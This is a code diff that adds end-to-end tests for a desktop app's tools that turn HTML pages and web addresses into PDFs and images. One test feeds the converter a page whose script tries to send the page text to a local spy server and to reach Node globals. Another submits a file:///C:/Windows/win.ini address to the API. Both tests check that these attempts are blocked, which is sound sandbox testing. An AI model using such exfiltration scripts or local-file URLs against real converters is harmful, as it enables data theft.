@@ -140,3 +140,90 @@ test('the live camera opens in the Scanner on Android', async ({ page }) => {
 	await expect(page.getByTestId('scan-video')).toHaveAttribute('data-live', 'true', { timeout: 40_000 });
 	await expect.poll(() => page.getByTestId('scan-video').evaluate((v: HTMLVideoElement) => v.videoWidth), { timeout: 20_000 }).toBeGreaterThan(0);
 });
+
+/** The tools that ran on the server and now run in the desktop app itself (apps/desktop/local.mjs). */
+test.describe('web pages to PDF and pictures, inside the app', () => {
+	test.skip(process.env.APP_SHELL === 'android', 'desktop only');
+	const pdfText = async (bytes: Buffer) => {
+		const { getDocument } = await import('pdfjs-dist/legacy/build/pdf.mjs');
+		const doc = await getDocument({ data: new Uint8Array(bytes), verbosity: 0 }).promise;
+		const items = (await (await doc.getPage(1)).getTextContent()).items;
+		const raw = items.map((i) => ('str' in i ? i.str : '')).join(' ');
+		// Chromium writes Arabic as joined letter shapes, last letter first: read it back as letters.
+		const text = raw + ' ' + [...raw.normalize('NFKC').replace(/ی/g, 'ي').replace(/\s/g, '')].reverse().join('');
+		return { pages: doc.numPages, text };
+	};
+	/** A small site on this computer; notes which pages were asked for. */
+	async function site(html: string) {
+		const { createServer } = await import('node:http');
+		const asked: string[] = [];
+		const server = createServer((req, res) => {
+			asked.push(req.url ?? '');
+			res.setHeader('content-type', 'text/html; charset=utf-8');
+			res.end(html);
+		});
+		await new Promise<void>((r) => server.listen(0, '127.0.0.1', r));
+		const { port } = server.address() as { port: number };
+		return { url: `http://127.0.0.1:${port}/`, asked, close: () => server.close() };
+	}
+
+	test('a saved HTML page becomes a PDF, and cannot call anywhere', async ({ page }) => {
+		const spy = await site('x');
+		const html = `<!doctype html><meta charset="utf-8"><body dir="rtl"><h1>تقرير الصيانة</h1><img src="${spy.url}pixel.png"><script>fetch("${spy.url}secret?" + document.body.innerText);document.body.append(" node:" + typeof require + typeof process)</script>`;
+		await page.goto('en/html-to-pdf/');
+		await page.getByTestId('file-input').setInputFiles([{ name: 'page.html', mimeType: 'text/html', buffer: Buffer.from(html) }]);
+		await page.getByTestId('run').click();
+		await expect(page.locator('[data-status="done"]')).toBeVisible({ timeout: 50_000 });
+		const dl = page.waitForEvent('download');
+		await page.getByRole('button', { name: /^Save (?!all)/ }).first().click();
+		const file = await dl;
+		expect(file.suggestedFilename()).toBe('page.pdf');
+		const { text } = await pdfText(readFileSync((await file.path())!));
+		expect(text).toContain('الصيانة');
+		expect(text).toContain('undefinedundefined');
+		expect(spy.asked).toEqual([]);
+		spy.close();
+	});
+
+	test('a web address becomes a PDF and a whole-page picture', async ({ page }) => {
+		const web = await site('<!doctype html><meta charset="utf-8"><body style="margin:0"><h1>صفحة ويب</h1><div style="height:3000px;background:linear-gradient(red,blue)"></div><p>آخر الصفحة</p>');
+		await page.goto('en/url-to-pdf/');
+		await page.getByTestId('web-url').fill(web.url);
+		await page.getByRole('button', { name: 'Convert' }).click();
+		await expect(page.getByTestId('web-result')).toBeVisible({ timeout: 50_000 });
+		const dl = page.waitForEvent('download');
+		await page.getByTestId('web-result').getByRole('button').click();
+		const { pages, text } = await pdfText(readFileSync((await (await dl).path())!));
+		expect(text).toContain('صفحة');
+		expect(pages).toBeGreaterThan(2);
+
+		await page.goto('en/url-to-image/');
+		await page.getByTestId('web-url').fill(web.url);
+		await page.getByRole('button', { name: 'Convert' }).click();
+		const img = page.getByTestId('web-result').locator('img');
+		await expect(img).toBeVisible({ timeout: 50_000 });
+		const size = await img.evaluate(async (i: HTMLImageElement) => (await i.decode(), [i.naturalWidth, i.naturalHeight]));
+		expect(size[0]).toBe(1366);
+		expect(size[1]).toBeGreaterThan(3000);
+		web.close();
+	});
+
+	test('a page that is not there, and an address that is not the web, are explained', async ({ page }) => {
+		await page.goto('en/url-to-pdf/');
+		await page.getByTestId('web-url').fill('http://127.0.0.1:9/');
+		await page.getByRole('button', { name: 'Convert' }).click();
+		await expect(page.getByRole('alert')).toContainText('could not be opened', { timeout: 30_000 });
+		const codes = await page.evaluate(async () => {
+			const out: number[] = [];
+			for (const url of ['file:///C:/Windows/win.ini', 'app://office-lab/ar/', 'http://a:b@127.0.0.1/', 'x']) {
+				const f = new FormData();
+				f.append('url', url);
+				f.append('options', '{}');
+				out.push((await fetch('/api/convert/url-to-pdf', { method: 'POST', body: f })).status);
+			}
+			out.push((await fetch('/api/convert/constructor', { method: 'POST', body: new FormData() })).status);
+			return out;
+		});
+		expect(codes).toEqual([422, 422, 422, 422, 404]);
+	});
+});
